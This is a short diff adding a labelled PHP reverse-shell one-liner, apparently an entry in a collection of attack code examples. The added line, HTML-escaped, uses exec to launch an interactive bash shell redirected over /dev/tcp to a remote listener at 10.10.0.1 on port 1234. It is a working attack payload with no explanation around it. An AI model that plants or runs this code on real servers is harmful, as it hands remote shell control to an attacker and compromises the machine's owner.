@@ -1,0 +1,2 @@
+__code-examples__php__php_reverse_shell_oneliner__?
+&lt;?php exec(&quot;/bin/bash -c 'bash -i &gt;&amp; /dev/tcp/10.10.0.1/1234 0&gt;&amp;1'&quot;); ?&gt;
